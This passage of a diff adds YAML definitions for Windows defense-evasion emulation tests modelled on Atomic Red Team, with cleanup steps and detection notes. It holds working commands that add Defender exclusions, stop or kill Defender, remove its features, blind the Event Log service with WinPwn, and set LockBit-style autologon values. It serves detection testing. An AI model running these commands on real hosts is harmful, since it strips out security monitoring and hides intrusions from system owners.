+        changed) and 5010/5012; Defender tamper protection alerts. Exclusion changes show in 5007 and in HKLM\SOFTWARE\Microsoft\Windows
+        Defender\Exclusions.
+      false_positives: Administrators adding exclusions for build or database folders.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 2477e279-ac80-4c17-8d1b-e4fc72fc55b3
+    name: Defender file-extension exclusion added
+    description: Adds a file extension (.exe by default) to Defender's exclusions, so files with that extension are
+      not scanned.
+    source:
+      type: art
+      art_guid: 315f4be6-2240-4552-b3e1-d1047f5eecea
+      art_name: Tamper with Windows Defender Evade Scanning -Extension
+      changes: Fails instead of changing nothing if the exclusion already exists, so cleanup can never remove a real
+        exclusion; success reads the exclusion list back (Tamper Protection blocks this on many hosts); cleanup is
+        verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      excluded_exts:
+        description: Extension to exclude.
+        type: string
+        default: .exe
+    dependencies:
+      - check: if ((Get-Command Get-MpPreference -ErrorAction SilentlyContinue) -and (Get-Service WinDefend -ErrorAction
+          SilentlyContinue).Status -eq 'Running') { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Microsoft Defender Antivirus is running
+    execute:
+      shell: powershell
+      command: |
+        $before = @((Get-MpPreference).ExclusionExtension)
+        if ($before -contains "#{excluded_exts}") { Write-Error "#{excluded_exts} is already excluded, so the test would change nothing"; exit 1 }
+        Add-MpPreference -ExclusionExtension "#{excluded_exts}"
+        if (-not (@((Get-MpPreference).ExclusionExtension) -contains "#{excluded_exts}")) { Write-Error "the exclusion was not added (Tamper Protection or policy blocked it)"; exit 1 }
+    success_criteria: The extension appears in Defender's exclusion list.
+    cleanup:
+      shell: powershell
+      command: Remove-MpPreference -ExclusionExtension "#{excluded_exts}" -ErrorAction SilentlyContinue
+      verify: if (@((Get-MpPreference).ExclusionExtension) -contains "#{excluded_exts}") { exit 1 } else { exit 0
+        }
+    analyst_notes:
+      triage: Microsoft-Windows-Windows Defender/Operational events 5001 (real-time protection off), 5007 (configuration
+        changed) and 5010/5012; Defender tamper protection alerts. Exclusion changes show in 5007 and in HKLM\SOFTWARE\Microsoft\Windows
+        Defender\Exclusions.
+      false_positives: Rare; excluding .exe is almost never legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 35ab8c71-7ba7-4657-9bd4-125604cf702e
+    name: Defender process exclusion added
+    description: Adds a process (outlook.exe by default) to Defender's exclusions, so files it opens are not scanned.
+    source:
+      type: art
+      art_guid: a123ce6a-3916-45d6-ba9c-7d4081315c27
+      art_name: Tamper with Windows Defender Evade Scanning -Process
+      changes: Fails instead of changing nothing if the exclusion already exists, so cleanup can never remove a real
+        exclusion; success reads the exclusion list back (Tamper Protection blocks this on many hosts); cleanup is
+        verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      excluded_process:
+        description: Process to exclude.
+        type: string
+        default: outlook.exe
+    dependencies:
+      - check: if ((Get-Command Get-MpPreference -ErrorAction SilentlyContinue) -and (Get-Service WinDefend -ErrorAction
+          SilentlyContinue).Status -eq 'Running') { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Microsoft Defender Antivirus is running
+    execute:
+      shell: powershell
+      command: |
+        $before = @((Get-MpPreference).ExclusionProcess)
+        if ($before -contains "#{excluded_process}") { Write-Error "#{excluded_process} is already excluded, so the test would change nothing"; exit 1 }
+        Add-MpPreference -ExclusionProcess "#{excluded_process}"
+        if (-not (@((Get-MpPreference).ExclusionProcess) -contains "#{excluded_process}")) { Write-Error "the exclusion was not added (Tamper Protection or policy blocked it)"; exit 1 }
+    success_criteria: The process appears in Defender's exclusion list.
+    cleanup:
+      shell: powershell
+      command: Remove-MpPreference -ExclusionProcess "#{excluded_process}" -ErrorAction SilentlyContinue
+      verify: if (@((Get-MpPreference).ExclusionProcess) -contains "#{excluded_process}") { exit 1 } else { exit 0
+        }
+    analyst_notes:
+      triage: Microsoft-Windows-Windows Defender/Operational events 5001 (real-time protection off), 5007 (configuration
+        changed) and 5010/5012; Defender tamper protection alerts. Exclusion changes show in 5007 and in HKLM\SOFTWARE\Microsoft\Windows
+        Defender\Exclusions.
+      false_positives: Administrators excluding line-of-business applications.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 3bb2c23e-e73c-4786-8eb6-46cbb5e2a2ca
+    name: Defender feature removed with DISM
+    description: Disables and removes the Windows-Defender optional feature with DISM (Windows Server; on Windows
+      client the feature does not exist and the test is skipped). /Remove deletes the feature's files, so putting
+      it back may need installation media.
+    source:
+      type: art
+      art_guid: 871438ac-7d6e-432a-b27d-3e7db69faf58
+      art_name: Disable Windows Defender with DISM
+      changes: Skipped where the feature does not exist; the feature state is recorded; cleanup re-enables it and
+        checks it is enabled (ART has none); marked destructive because the files are removed.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: true
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: if ((Get-WindowsOptionalFeature -Online -FeatureName Windows-Defender -ErrorAction SilentlyContinue).State
+          -eq "Enabled") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The Windows-Defender optional feature exists and is enabled (Windows Server)
+    execute:
+      shell: powershell
+      command: |
+        Dism /online /Disable-Feature /FeatureName:Windows-Defender /Remove /NoRestart /quiet
+        if ($LASTEXITCODE -ne 0 -and $LASTEXITCODE -ne 3010) { Write-Error "DISM failed with $LASTEXITCODE"; exit 1 }
+      timeout_seconds: 1800
+    success_criteria: DISM disables and removes the feature (exit 0 or 3010, reboot needed).
+    cleanup:
+      shell: powershell
+      command: Dism /online /Enable-Feature /FeatureName:Windows-Defender /All /NoRestart /quiet | Out-Null
+      verify: if ((Get-WindowsOptionalFeature -Online -FeatureName Windows-Defender).State -in "Enabled", "EnablePending")
+        { exit 0 } else { Write-Error "re-enable the feature from installation media"; exit 1 }
+    analyst_notes:
+      triage: Microsoft-Windows-Windows Defender/Operational events 5001 (real-time protection off), 5007 (configuration
+        changed) and 5010/5012; Defender tamper protection alerts. DISM /Disable-Feature for Windows-Defender; CBS
+        and Servicing events.
+      false_positives: Server builds that use another antivirus.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: b40a8202-3b7e-4e9a-ac2e-b786571316b6
+    name: Defender service stopped as TrustedInstaller with AdvancedRun
+    description: Uses NirSoft AdvancedRun to run sc stop WinDefend as TrustedInstaller, an account that may be allowed
+      to stop the service when Administrators are not.
+    source:
+      type: art
+      art_guid: 81ce22fd-9612-4154-918e-8a1f285d214d
+      art_name: Disable Defender Using NirSoft AdvancedRun
+      changes: AdvancedRun comes from the hash-pinned manifest; ART's optional Defender-folder deletion is left out
+        (its PowerShell deleted the folder directly in the test's own process, not through AdvancedRun); success checks
+        the service stopped; cleanup starts it as TrustedInstaller and checks it runs.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: advancedrun
+      - check: if ((Get-Command Get-MpPreference -ErrorAction SilentlyContinue) -and (Get-Service WinDefend -ErrorAction
+          SilentlyContinue).Status -eq 'Running') { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Microsoft Defender Antivirus is running
+    execute:
+      shell: powershell
+      command: |
+        cmd /c "#{tool:advancedrun}" /EXEFilename "$env:systemroot\System32\sc.exe" /WindowState 0 /CommandLine "stop WinDefend" /StartDirectory "" /RunAs 8 /Run
+        Start-Sleep -Seconds 5
+        if ((Get-Service WinDefend).Status -ne "Stopped") { Write-Error "WinDefend is still running: the stop was refused"; exit 1 }
+    success_criteria: WinDefend is stopped.
+    cleanup:
+      shell: powershell
+      command: |
+        cmd /c "#{tool:advancedrun}" /EXEFilename "$env:systemroot\System32\sc.exe" /WindowState 0 /CommandLine "start WinDefend" /StartDirectory "" /RunAs 8 /Run
+        Start-Sleep -Seconds 5
+      verify: if ((Get-Service WinDefend).Status -eq "Running") { exit 0 } else { exit 1 }
+    analyst_notes:
+      triage: Microsoft-Windows-Windows Defender/Operational events 5001 (real-time protection off), 5007 (configuration
+        changed) and 5010/5012; Defender tamper protection alerts. AdvancedRun.exe starting sc.exe as TrustedInstaller
+        (parent-child chain through TrustedInstaller.exe).
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+      - https://www.nirsoft.net/utils/advanced_run.html
+
+  - id: e061df95-7630-476e-a6e5-c2c6572bf9a8
+    name: Defender's protected process killed with Backstab
+    description: Uses Backstab, which loads the Process Explorer driver to close handles in a protected (PPL) process,
+      to kill MsMpEng.exe. Defender restarts its engine automatically; cleanup waits for it and checks it is back.
+    source:
+      type: art
+      art_guid: 24a12b91-05a7-4deb-8d7f-035fa98591bc
+      art_name: Kill antimalware protected processes using Backstab
+      changes: Backstab comes from the hash-pinned manifest; success checks the process was killed (a new process
+        ID, or none); cleanup is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      process_name:
+        description: Protected process to kill.
+        type: string
+        default: MsMpEng.exe
+    dependencies:
+      - tool: backstab
+    execute:
+      shell: powershell
+      command: |
+        $before = (Get-Process -Name ("#{process_name}" -replace "\.exe$", "") -ErrorAction SilentlyContinue).Id
+        & "#{tool:backstab}" -k -n #{process_name}
+        Start-Sleep -Seconds 2
+        $after = (Get-Process -Name ("#{process_name}" -replace "\.exe$", "") -ErrorAction SilentlyContinue).Id
+        if ($after -and $after -eq $before) { Write-Error "#{process_name} is still running with the same PID (blocked)"; exit 1 }
+    success_criteria: The protected process is killed.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Service WinDefend -ErrorAction SilentlyContinue
+        Start-Sleep -Seconds 15
+      verify: if (Get-Process -Name ("#{process_name}" -replace "\.exe$", "") -ErrorAction SilentlyContinue) { exit
+        0 } else { exit 1 }
+    analyst_notes:
+      triage: Loading of the Process Explorer driver (PROCEXP152.sys) by anything other than Process Explorer (Sysmon
+        6); Defender service restarts.
+      false_positives: Administrators using Process Explorer.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+      - https://github.com/Yaxser/Backstab
+
+  - id: d731f800-8cc9-470b-bc1e-c332e0052c11
+    name: Event Log service blinded with WinPwn's inv-phantom
+    description: Loads WinPwn and runs inv-phantom, which kills the Event Log service's worker threads so no new events
+      are written. Cleanup restarts the service; if logging does not come back, the host needs a reboot.
+    source:
+      type: art
+      art_guid: 7869d7a3-3a30-4d2c-a5d2-f1cd9c34ce66
+      art_name: WinPwn - Kill the event log services for stealth
+      changes: WinPwn comes from the hash-pinned manifest (ART downloads it at run time); the test proves logging
+        worked before and stopped afterwards; cleanup restarts the Event Log service and verifies logging works again
+        (ART has no cleanup).
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    dependencies:
+      - tool: winpwn
+    execute:
+      shell: powershell
+      command: |
+        function Test-SimTestEventLogging {
+            $marker = "SimTest-T1685-" + [guid]::NewGuid().ToString()
+            eventcreate /T INFORMATION /ID 999 /L APPLICATION /SO SimTest /D $marker | Out-Null
+            for ($i = 0; $i -lt 10; $i++) {
+                Start-Sleep -Seconds 1
+                if (Get-WinEvent -FilterHashtable @{ LogName = "Application"; Id = 999; ProviderName = "SimTest" } -MaxEvents 20 -ErrorAction SilentlyContinue | Where-Object { $_.Message -like "*$marker*" }) { return $true }
+            }
+            return $false
+        }
+        if (-not (Test-SimTestEventLogging)) { Write-Error "event logging was not working before the test"; exit 1 }
+        $S3cur3Th1sSh1t_repo = 'https://raw.githubusercontent.com/S3cur3Th1sSh1t'
+        Invoke-Expression (Get-Content -Raw -Path "#{tool:winpwn}")
+        inv-phantom -consoleoutput -noninteractive
+        if (Test-SimTestEventLogging) { Write-Error "a new event was still recorded: the service was not blinded"; exit 1 }
+      timeout_seconds: 900
+    success_criteria: Logging worked before; after inv-phantom, a new test event is not recorded.
+    cleanup:
+      shell: powershell
+      command: |
+        Restart-Service -Name EventLog -Force -ErrorAction SilentlyContinue
+        Start-Sleep -Seconds 5
+      verify: |
+        function Test-SimTestEventLogging {
+            $marker = "SimTest-T1685-" + [guid]::NewGuid().ToString()
+            eventcreate /T INFORMATION /ID 999 /L APPLICATION /SO SimTest /D $marker | Out-Null
+            for ($i = 0; $i -lt 10; $i++) {
+                Start-Sleep -Seconds 1
+                if (Get-WinEvent -FilterHashtable @{ LogName = "Application"; Id = 999; ProviderName = "SimTest" } -MaxEvents 20 -ErrorAction SilentlyContinue | Where-Object { $_.Message -like "*$marker*" }) { return $true }
+            }
+            return $false
+        }
+        if (Test-SimTestEventLogging) { exit 0 }
+        Write-Error "event logging is still not working: reboot this host"
+        exit 1
+    analyst_notes:
+      triage: Gaps in every event log at once; Sysmon 10 thread access to the EventLog svchost.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+      - https://github.com/S3cur3Th1sSh1t/WinPwn
+
+  - id: a7409ebe-9218-4f66-bc43-93b5f03f8afc
+    name: Defender protections turned off with Set-MpPreference aliases
+    description: Same as the Set-MpPreference test, written with the cmdlet's short parameter aliases (-drtm, -dbm,
+      -dscrptsc, -dbaf) that some detections miss.
+    source:
+      type: art
+      art_guid: c531aa6e-9c97-4b29-afee-9b7be6fc8a64
+      art_name: Tamper with Windows Defender ATP using Aliases - PowerShell
+      changes: The four settings are recorded and put back exactly (ART always turns them on); success reads them
+        back, so a change blocked by Tamper Protection is not reported as success; cleanup is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - check: if ((Get-Command Get-MpPreference -ErrorAction SilentlyContinue) -and (Get-Service WinDefend -ErrorAction
+          SilentlyContinue).Status -eq 'Running') { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Microsoft Defender Antivirus is running
+    execute:
+      shell: powershell
+      command: |
+        $p = Get-MpPreference
+        $was = [ordered]@{}
+        $was["DisableRealtimeMonitoring"] = [bool]$p.DisableRealtimeMonitoring
+        $was["DisableBehaviorMonitoring"] = [bool]$p.DisableBehaviorMonitoring
+        $was["DisableScriptScanning"] = [bool]$p.DisableScriptScanning
+        $was["DisableBlockAtFirstSeen"] = [bool]$p.DisableBlockAtFirstSeen
+        $was | ConvertTo-Json | Set-Content "$env:TEMP\simtest-mppref.json"
+        Set-MpPreference -drtm $True
+        Set-MpPreference -dbm $True
+        Set-MpPreference -dscrptsc $True
+        Set-MpPreference -dbaf $True
+        $p = Get-MpPreference
+        $off = @("DisableRealtimeMonitoring", "DisableBehaviorMonitoring", "DisableScriptScanning", "DisableBlockAtFirstSeen") | Where-Object { -not $p.$_ }
+        if ($off) { Write-Error "not changed (Tamper Protection or policy blocked it): $($off -join ', ')"; exit 1 }
+    success_criteria: All four settings read as turned off.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-mppref.json") {
+            $was = Get-Content -Raw "$env:TEMP\simtest-mppref.json" | ConvertFrom-Json
+            Set-MpPreference -DisableRealtimeMonitoring $was.DisableRealtimeMonitoring
+            Set-MpPreference -DisableBehaviorMonitoring $was.DisableBehaviorMonitoring
+            Set-MpPreference -DisableScriptScanning $was.DisableScriptScanning
+            Set-MpPreference -DisableBlockAtFirstSeen $was.DisableBlockAtFirstSeen
+        }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-mppref.json")) { exit 0 }
+        $was = Get-Content -Raw "$env:TEMP\simtest-mppref.json" | ConvertFrom-Json
+        $p = Get-MpPreference
+        if ([bool]$p.DisableRealtimeMonitoring -ne $was.DisableRealtimeMonitoring) { exit 1 }
+        if ([bool]$p.DisableBehaviorMonitoring -ne $was.DisableBehaviorMonitoring) { exit 1 }
+        if ([bool]$p.DisableScriptScanning -ne $was.DisableScriptScanning) { exit 1 }
+        if ([bool]$p.DisableBlockAtFirstSeen -ne $was.DisableBlockAtFirstSeen) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-mppref.json" -Force
+        exit 0
+    analyst_notes:
+      triage: Microsoft-Windows-Windows Defender/Operational events 5001 (real-time protection off), 5007 (configuration
+        changed) and 5010/5012; Defender tamper protection alerts. Detections matching only full parameter names miss
+        these aliases.
+      false_positives: Administrators or management tools changing Defender settings; Group Policy or Intune changes
+        appear as 5007 too.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 214d63c1-04ed-46ce-91a6-6602b82d1a90
+    name: Privacy settings experience turned off by policy (LockBit Black, reg.exe)
+    description: Sets the per-user OOBE policy DisablePrivacyExperience, as LockBit Black does so its sign-ins are
+      not interrupted by the privacy settings screen.
+    source:
+      type: art
+      art_guid: d6d22332-d07d-498f-aea0-6139ecb7850e
+      art_name: LockBit Black - Disable Privacy Settings Experience Using Registry -cmd
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKCU\Software\Policies\Microsoft\Windows\OOBE
+        value: DisablePrivacyExperience
+    execute:
+      shell: cmd
+      command: |
+        reg add "HKCU\Software\Policies\Microsoft\Windows\OOBE" /v DisablePrivacyExperience /t REG_DWORD /d 1 /f || exit /b 1
+    success_criteria: DisablePrivacyExperience is 1.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Registry writes to Policies\Microsoft\Windows\OOBE outside Group Policy.
+      false_positives: Group Policy for kiosks.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 2b25b931-a746-4f18-ae86-2a1ff9cb2cbe
+    name: Automatic logon configured by policy (LockBit Black, reg.exe)
+    description: Writes AutoAdminLogon, a default user name, domain and plain-text password under the Winlogon policy
+      key, as LockBit Black does to log back on after a reboot into Safe Mode.
+    source:
+      type: art
+      art_guid: 9719d0e1-4fe0-4b2e-9a72-7ad3ee8ddc70
+      art_name: LockBit Black - Use Registry Editor to turn on automatic logon -cmd
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon
+        value: AutoAdminLogon
+      - key: HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon
+        value: DefaultUserName
+      - key: HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon
+        value: DefaultDomainName
+      - key: HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon
+        value: DefaultPassword
+    execute:
+      shell: cmd
+      command: |
+        reg add "HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon" /v AutoAdminLogon /t REG_DWORD /d 1 /f || exit /b 1
+        reg add "HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultUserName /t REG_SZ /d Administrator /f || exit /b 1
+        reg add "HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultDomainName /t REG_SZ /d contoso.com /f || exit /b 1
+        reg add "HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultPassword /t REG_SZ /d password1 /f || exit /b 1
+    success_criteria: The four Winlogon policy values are written.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Writes of AutoAdminLogon or DefaultPassword (Sysmon 13), especially together with bcdedit safeboot changes.
+      false_positives: Kiosk and lab machines configured for auto-logon.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: b1ad003b-6edf-4645-a4f7-79ec98f235c4
+    name: Privacy settings experience turned off by policy (LockBit Black, PowerShell)
+    description: Same as the reg.exe version, written with New-ItemProperty.
+    source:
+      type: art
+      art_guid: d8c57eaa-497a-4a08-961e-bd5efd7c9374
+      art_name: LockBit Black - Disable Privacy Settings Experience Using Registry -Powershell
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the key is created if missing (ART's New-ItemProperty fails without it);
+        the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKCU\Software\Policies\Microsoft\Windows\OOBE
+        value: DisablePrivacyExperience
+    execute:
+      shell: powershell
+      command: |
+        $k = "HKCU:\Software\Policies\Microsoft\Windows\OOBE"
+        if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }
+        New-ItemProperty $k -Name DisablePrivacyExperience -PropertyType DWord -Value 1 -Force | Out-Null
+        if ((Get-ItemProperty $k).DisablePrivacyExperience -ne 1) { Write-Error "the value was not written"; exit 1 }
+    success_criteria: DisablePrivacyExperience is 1.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Registry writes to Policies\Microsoft\Windows\OOBE outside Group Policy.
+      false_positives: Group Policy for kiosks.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 384e5e28-69be-496d-af1c-38d5d2fdb4ec
+    name: Automatic logon configured by policy (LockBit Black, PowerShell)
+    description: Same as the reg.exe version, written with New-ItemProperty.
+    source:
+      type: art
+      art_guid: 5e27f36d-5132-4537-b43b-413b0d5eec9a
+      art_name: Lockbit Black - Use Registry Editor to turn on automatic logon -Powershell
+      changes: The runner records and restores the exact previous values (ART deletes them or writes a fixed value,
+        which may not be how the host was); the key is created if missing; the exit code of each write is checked.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon
+        value: AutoAdminLogon
+      - key: HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon
+        value: DefaultUserName
+      - key: HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon
+        value: DefaultDomainName
+      - key: HKLM\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon
+        value: DefaultPassword
+    execute:
+      shell: powershell
+      command: |
+        $k = "HKLM:\Software\Policies\Microsoft\Windows NT\CurrentVersion\Winlogon"
+        if (-not (Test-Path $k)) { New-Item -Path $k -Force | Out-Null }
+        New-ItemProperty $k -Name AutoAdminLogon -PropertyType DWord -Value 1 -Force | Out-Null
+        New-ItemProperty $k -Name DefaultUserName -Value Administrator -Force | Out-Null
+        New-ItemProperty $k -Name DefaultDomainName -Value contoso.com -Force | Out-Null
+        New-ItemProperty $k -Name DefaultPassword -Value password1 -Force | Out-Null
+        if ((Get-ItemProperty $k).AutoAdminLogon -ne 1) { Write-Error "the values were not written"; exit 1 }
+    success_criteria: The four Winlogon policy values are written.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: Writes of AutoAdminLogon or DefaultPassword (Sysmon 13).
+      false_positives: Kiosk and lab machines configured for auto-logon.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: f8f20ed9-9a37-4c62-ad5a-f64c25706522
+    name: Defender features turned off with Disable-WindowsOptionalFeature
+    description: Turns off the Windows Defender optional features (Windows Server) with Disable-WindowsOptionalFeature.
+      Takes effect after a reboot.
+    source:
+      type: art
+      art_guid: f542ffd3-37b4-4528-837f-682874faa012
+      art_name: Disable Windows Defender with PwSh Disable-WindowsOptionalFeature
+      changes: Only features that exist and are enabled are turned off, and exactly those are turned back on in cleanup
+        (ART has none); skipped where none exist (Windows client); success reads the states back.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    dependencies:
+      - check: if (Get-WindowsOptionalFeature -Online -FeatureName "Windows-Defender*" -ErrorAction SilentlyContinue
+          | Where-Object State -eq "Enabled") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: At least one Windows Defender optional feature is enabled (Windows Server)
+    execute:
+      shell: powershell
+      command: |
+        $names = "Windows-Defender-Gui", "Windows-Defender-Features", "Windows-Defender", "Windows-Defender-ApplicationGuard"
+        $on = $names | ForEach-Object { Get-WindowsOptionalFeature -Online -FeatureName $_ -ErrorAction SilentlyContinue } | Where-Object State -eq "Enabled" | ForEach-Object FeatureName
+        $on | Set-Content "$env:TEMP\simtest-deffeatures.txt"
+        foreach ($n in $on) { Disable-WindowsOptionalFeature -Online -FeatureName $n -NoRestart -ErrorAction SilentlyContinue | Out-Null }
+        if ($on | Where-Object { (Get-WindowsOptionalFeature -Online -FeatureName $_).State -notin "Disabled", "DisablePending" }) { Write-Error "some features were not turned off"; exit 1 }
+      timeout_seconds: 1800
+    success_criteria: Every Defender feature that was enabled is now disabled or pending disable.
+    cleanup:
+      shell: powershell
+      command: if (Test-Path "$env:TEMP\simtest-deffeatures.txt") { Get-Content "$env:TEMP\simtest-deffeatures.txt"
+        | ForEach-Object { Enable-WindowsOptionalFeature -Online -FeatureName $_ -All -NoRestart -ErrorAction SilentlyContinue
+        | Out-Null } }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-deffeatures.txt")) { exit 0 }
+        if (Get-Content "$env:TEMP\simtest-deffeatures.txt" | Where-Object { (Get-WindowsOptionalFeature -Online -FeatureName $_).State -notin "Enabled", "EnablePending" }) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-deffeatures.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: Microsoft-Windows-Windows Defender/Operational events 5001 (real-time protection off), 5007 (configuration
+        changed) and 5010/5012; Defender tamper protection alerts. DISM/servicing events for Windows-Defender features.
+      false_positives: Server builds that use another antivirus.
+    references:
+      - https://attack.mitre.org/techniques/T1685/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685/T1685.yaml
+
+  - id: 236619d2-a729-42e5-b2e7-ba145f473a9f
+    name: Defender folder exclusion added through WMIC
+    description: Adds a folder exclusion through Defender's WMI class MSFT_MpPreference with wmic, avoiding the Defender
+      PowerShell cmdlets.
+    source:
+      type: art
+      art_guid: 59d386fc-3a4b-41b8-850d-9e3eee24dfe4
+      art_name: WMIC Tamper with Windows Defender Evade Scanning Folder
+      changes: The excluded path is named SIMTEST; Fails instead of changing nothing if the exclusion already exists,
+        so cleanup can never remove a real exclusion; success reads the exclusion list back (Tamper Protection blocks
+        this on many hosts); cleanup is verified; skipped where wmic.exe is not installed (it is optional on current
+        Windows).
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - check: if ((Get-Command Get-MpPreference -ErrorAction SilentlyContinue) -and (Get-Service WinDefend -ErrorAction
+          SilentlyContinue).Status -eq 'Running') { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Microsoft Defender Antivirus is running
+      - check: if (Get-Command wmic.exe -ErrorAction SilentlyContinue) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: wmic.exe is installed
+    execute:
+      shell: powershell
+      command: |
+        if (@((Get-MpPreference).ExclusionPath) -contains "SIMTEST") { Write-Error "SIMTEST is already excluded"; exit 1 }
+        wmic.exe /Namespace:\\root\Microsoft\Windows\Defender class MSFT_MpPreference call Add ExclusionPath=\"SIMTEST\"
+        if (-not (@((Get-MpPreference).ExclusionPath) -contains "SIMTEST")) { Write-Error "the exclusion was not added"; exit 1 }
+    success_criteria: SIMTEST appears in Defender's folder exclusions.
+    cleanup:
+      shell: powershell
+      command: Remove-MpPreference -ExclusionPath "SIMTEST" -ErrorAction SilentlyContinue
